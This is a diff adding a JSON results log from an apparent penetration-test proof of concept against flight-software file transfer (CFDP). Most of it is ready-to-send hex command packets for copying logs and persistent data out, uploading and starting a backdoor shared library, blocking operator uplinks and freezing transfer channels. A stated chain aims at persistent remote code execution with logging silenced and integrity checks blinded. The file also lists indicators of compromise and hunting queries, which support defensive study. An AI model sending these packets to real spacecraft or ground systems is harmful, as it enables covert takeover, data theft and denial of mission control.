@@ -1,0 +1,276 @@
+{
+  "poc_id": "POC-30",
+  "poc_name": "CFDP Bidirectional Backdoor (CS-21)",
+  "finding_id": "CS-21",
+  "timestamp": "20260504_101227",
+  "cfs_host": "127.0.0.1",
+  "ci_port": 1234,
+  "cf_mid": "0x18B3",
+  "cfdp_pdu_port": 1235,
+  "attacker_ip": "127.0.0.1",
+  "dry_run": false,
+  "mitre_attack": [
+    "T1041 (Exfiltration Over C2 Channel)",
+    "T1105 (Ingress Tool Transfer)",
+    "T1059.004 (Command Interpreter: Unix Shell)",
+    "T1070.004 (Indicator Removal: File Deletion)",
+    "T1071.001 (Application Layer Protocol)"
+  ],
+  "sparta": [
+    "EXF-0008 (Exfiltrate Data via CFDP/CCSDS)",
+    "EX-0001.01 (Code Execution via Spoofed Command)",
+    "LM-0002 (Lateral Movement via Shared Services)",
+    "FP-0001 (Footprint Reduction)"
+  ],
+  "success": true,
+  "phase_a": {
+    "cf_active": false,
+    "active_mid": null,
+    "mids_probed": [
+      "0x18B3"
+    ],
+    "noop_hex": "18b3c00000010095",
+    "note": "CF app not detected — Draco rc5 default bundle does NOT include CF. Exfil and upload packets documented for deployments with CF enabled.",
+    "evs_new_lines": []
+  },
+  "phase_b": {
+    "pkts": [
+      {
+        "cmd": "WRITE_QUEUE_INFO (pending)",
+        "hex": "18b3c00100430e8900002f63662f63665f71756575655f70656e64696e672e64617400000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "len": 74
+      },
+      {
+        "cmd": "WRITE_QUEUE_INFO (active)",
+        "hex": "18b3c00200430ef800012f63662f63665f71756575655f6163746976652e6461740000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "len": 74
+      },
+      {
+        "cmd": "WRITE_QUEUE_INFO (history)",
+        "hex": "18b3c00300430e9400022f63662f63665f71756575655f686973746f72792e64617400000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "len": 74
+      }
+    ],
+    "evs_lines": []
+  },
+  "phase_c": {
+    "tx_targets": [
+      {
+        "src": "/cf/cfe_evs.log",
+        "dst": "/tmp/exfil/cfe_evs.log",
+        "desc": "EVS event log — full attack timeline",
+        "hex": "18b3c004008702310001000018002f63662f6366655f6576732e6c6f67000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f746d702f657866696c2f6366655f6576732e6c6f67000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "len": 142
+      },
+      {
+        "src": "/cf/es_app_query.dat",
+        "dst": "/tmp/exfil/es_app_query.dat",
+        "desc": "ES app list — enumerate all apps",
+        "hex": "18b3c005008702300001000018002f63662f65735f6170705f71756572792e64617400000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f746d702f657866696c2f65735f6170705f71756572792e64617400000000000000000000000000000000000000000000000000000000000000000000000000",
+        "len": 142
+      },
+      {
+        "src": "/cf/es_syslog.txt",
+        "dst": "/tmp/exfil/es_syslog.txt",
+        "desc": "ES syslog — startup / crash logs",
+        "hex": "18b3c006008702330001000018002f63662f65735f7379736c6f672e74787400000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f746d702f657866696c2f65735f7379736c6f672e74787400000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "len": 142
+      },
+      {
+        "src": "/cf/cfe_cds.dat",
+        "dst": "/tmp/exfil/cfe_cds.dat",
+        "desc": "CDS backing file — persistent data (POC-27)",
+        "hex": "18b3c007008702320001000018002f63662f6366655f6364732e646174000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f746d702f657866696c2f6366655f6364732e646174000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "len": 142
+      },
+      {
+        "src": "/cf/cf_queue_pending.dat",
+        "dst": "/tmp/exfil/cf_queue.dat",
+        "desc": "CF pending queue — transfer history",
+        "hex": "18b3c0080087021d0001000018002f63662f63665f71756575655f70656e64696e672e646174000000000000000000000000000000000000000000000000000000000000000000000000000000002f746d702f657866696c2f63665f71756575652e6461740000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "len": 142
+      },
+      {
+        "src": "/ram/cfe_evs.log",
+        "dst": "/tmp/exfil/ram_evs.log",
+        "desc": "EVS log from RAM — most recent events",
+        "hex": "18b3c009008702590001000018002f72616d2f6366655f6576732e6c6f670000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f746d702f657866696c2f72616d5f6576732e6c6f67000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "len": 142
+      }
+    ],
+    "pdus_received": 0,
+    "evs_lines": []
+  },
+  "phase_d": {
+    "upload_targets": [
+      {
+        "dst_path": "/cf/poc30_test.bin",
+        "file_size": 165,
+        "crc32": "0x5CE78DBC",
+        "pdu_count": 3,
+        "metadata_hex": "04002c01180001190700000000a5122f63662f706f6333305f746573742e62696e122f63662f706f6333305f746573742e62696e",
+        "eof_hex": "04000a011800011904005ce78dbc000000a5",
+        "desc": "POC-30 marker file (ELF header + ASCII marker)"
+      },
+      {
+        "dst_path": "/cf/poc30_bd.so",
+        "file_size": 293,
+        "crc32": "0x601D2898",
+        "pdu_count": 3,
+        "metadata_hex": "04002601180002190700000001250f2f63662f706f6333305f62642e736f0f2f63662f706f6333305f62642e736f",
+        "eof_hex": "04000a01180002190400601d289800000125",
+        "desc": "Backdoor .so marker (real deployment: compile poc30_bd.c)"
+      }
+    ],
+    "pdus_sent": 6,
+    "evs_lines": [],
+    "upload_confirmed": false
+  },
+  "phase_e": {
+    "chain_steps": [
+      {
+        "step": 1,
+        "cmd": "CFDP_UPLOAD",
+        "dst_path": "/cf/poc30_bd.so",
+        "pdu_count": 3,
+        "metadata_hex": "04002601180003190700000001250f2f63662f706f6333305f62642e736f0f2f63662f706f6333305f62642e736f"
+      },
+      {
+        "step": 3,
+        "cmd": "ES_START_APP [DOC-ONLY]",
+        "app_filename": "/cf/poc30_bd.so",
+        "entry_point": "POC30_BD_Main"
+      }
+    ],
+    "evs_lines": [],
+    "rce_confirmed": false
+  },
+  "phase_f": {
+    "polled_dirs": [
+      {
+        "dir": "/cf/upload/",
+        "desc": "CF automatic upload polling dir"
+      },
+      {
+        "dir": "/cf/uplink/",
+        "desc": "Alternative upload dir"
+      },
+      {
+        "dir": "/cf/pending/",
+        "desc": "CF pending transfer queue dir"
+      }
+    ],
+    "disable_pkts": [
+      {
+        "channel": 0,
+        "hex": "18b3c00a0002128e00"
+      },
+      {
+        "channel": 1,
+        "hex": "18b3c00b0002128e01"
+      },
+      {
+        "channel": 2,
+        "hex": "18b3c00c0002128a02"
+      },
+      {
+        "channel": 3,
+        "hex": "18b3c00d0002128a03"
+      }
+    ],
+    "enable_pkts": [
+      {
+        "channel": 0,
+        "hex": "18b3c00e0002118900"
+      },
+      {
+        "channel": 1,
+        "hex": "18b3c00f0002118901"
+      },
+      {
+        "channel": 2,
+        "hex": "18b3c0100002119502"
+      },
+      {
+        "channel": 3,
+        "hex": "18b3c0110002119503"
+      }
+    ],
+    "evs_lines": [],
+    "note": "Polling dir abuse: upload payload to /cf/upload/ → CF auto-sends to ground. DISABLE_DIR_POLLING blocks operator uplinks during attack window. Packets documented; --exec-polling to activate."
+  },
+  "phase_g": {
+    "freeze_pkts": [
+      {
+        "channel": 0,
+        "hex": "18b3c0120002048000"
+      },
+      {
+        "channel": 1,
+        "hex": "18b3c0130002048001"
+      },
+      {
+        "channel": 2,
+        "hex": "18b3c0140002048402"
+      },
+      {
+        "channel": 3,
+        "hex": "18b3c0150002048403"
+      }
+    ],
+    "evs_lines": [],
+    "note": "FREEZE documented but not sent (use --exec-freeze)"
+  },
+  "iocs": {
+    "network": [
+      "CCSDS APID 0x0B3 — CF CMD (TX_FILE, PLAYBACK, FREEZE)",
+      "UDP dst 127.0.0.1:1234 — CCSDS command channel",
+      "UDP dst 127.0.0.1:1235 — CFDP PDU rx socket (upload)",
+      "UDP src 127.0.0.1:5111 — attacker CFDP receiver (exfil)"
+    ],
+    "host": [
+      "EVS EID CF_TX_FILE_INF — file transfer initiated",
+      "EVS EID CF_CFDP_TRANS_*  — CFDP transaction events",
+      "EVS EID ES_START_APP_INF — RCE app loaded",
+      "File /cf/poc30_bd.so    — backdoor .so (should not exist)",
+      "File /cf/poc30_out.txt  — RCE command output",
+      "File /cf/cf_queue*.dat  — CF queue dumps (recon artifact)"
+    ],
+    "evs_eids": {
+      "CF_TX_FILE_INITIATED": "File exfiltration started",
+      "CF_PLAYBACK_DIR": "Directory playback (bulk exfil)",
+      "CF_FREEZE": "CF channels frozen (DoS indicator)",
+      "CF_CFDP_TRANSACTION": "CFDP transfer transaction event",
+      "ES_START_APP": "App loaded from CFDP-uploaded .so",
+      "ES_STOP_APP": "App stopped (cleanup after RCE)"
+    },
+    "hunting_queries": [
+      [
+        "EVS log CF activity",
+        "docker exec openc3-operator strings /ram/cfe_evs.log | grep -iE 'cf |cfdp|tx.file|playback'"
+      ],
+      [
+        "CF file artifacts",
+        "docker exec openc3-operator ls -la /cf/ | grep -E 'poc30|bd_.*\\.so|exfil'"
+      ],
+      [
+        "CCSDS CF CMD pcap",
+        "tshark -r capture.pcap -Y 'udp.dstport==1234 && data[0:2]==18B3' -T fields -e frame.time -e ip.src -e data"
+      ],
+      [
+        "CFDP PDU inbound pcap",
+        "tshark -r capture.pcap -Y 'udp.dstport==1235' -T fields -e frame.time -e ip.src -e data.len"
+      ]
+    ],
+    "poc_chain": {
+      "step_0": "POC-25 EVS silent → suppress all CF + MM + ES events",
+      "step_1": "POC-30 Phase D CFDP upload → /cf/backdoor.so",
+      "step_2": "POC-30 Phase E ES_START_APP → RCE",
+      "step_3": "POC-27 CDS implant → persist through reset",
+      "step_4": "POC-29 CS bypass → prevent CS from detecting .text patch",
+      "step_5": "POC-30 Phase C CF_TX_FILE → exfil logs + CDS",
+      "end_state": "Full persistent RCE, zero EVS traces, CS blind to code changes"
+    }
+  },
+  "success_reason": "CF not detected in Draco rc5 default bundle; CFDP + CF_TX_FILE packets sent (6 PDUs). Effective in CF-enabled deployments."
+}
